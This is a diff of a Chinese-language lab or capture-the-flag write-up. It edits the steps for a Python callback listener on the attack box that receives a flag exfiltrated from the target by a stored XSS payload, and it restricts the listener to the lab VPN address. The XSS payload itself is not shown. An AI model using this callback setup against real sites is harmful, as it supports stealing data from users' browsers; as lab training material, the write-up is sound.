@@ -53,10 +53,15 @@ $ ip -4 addr show tun0
 $ ip route get <TARGET_IP>
 ~~~
 
-将可达地址设置为 CALLBACK_IP。下面的监听程序只接受 /browser-proof 路径，并打印回传的 Flag：
+先在运行监听程序的终端中设置攻击沙箱在 Lab VPN/内网中可达的地址。不要使用公网地址，也不要绑定到 0.0.0.0；下面的监听程序只绑定到这个内网 IP，并仅接受 /browser-proof 路径：
+
+~~~bash
+$ export CALLBACK_IP="<ATTACKBOX_VPN_IP>"
+~~~
 
 ~~~bash
 $ cat > listener.py <<'PY'
+import os
 from http.server import BaseHTTPRequestHandler, HTTPServer
 from urllib.parse import urlsplit, parse_qs
 
@@ -73,18 +78,18 @@ class Handler(BaseHTTPRequestHandler):
     def log_message(self, *_):
         pass
 
-HTTPServer(("0.0.0.0", 9090), Handler).serve_forever()
+HTTPServer((os.environ["CALLBACK_IP"], 9090), Handler).serve_forever()
 PY
 $ python3 listener.py
 ~~~
 
-在运行上传与 Contact 请求的攻击沙箱终端中设置接收端地址（需要与 listener.py 所在终端分开时，可在两个终端分别设置相同的 CALLBACK_IP）：
+如果上传与 Contact 请求在另一个终端执行，也在该终端设置相同的 CALLBACK_IP：
 
 ~~~bash
 $ export CALLBACK_IP="<ATTACKBOX_VPN_IP>"
 ~~~
 
-确保 9090/TCP 仅在当前隔离 Lab 网络中可达，并且攻击沙箱允许该端口接收连接。
+确保靶机能够通过 Lab VPN/内网路由访问该 IP 的 9090/TCP，并由 ACL/主机防火墙限制来源；不要在公网接口开放此监听端口。
 
 ## 构造 Stored XSS
 
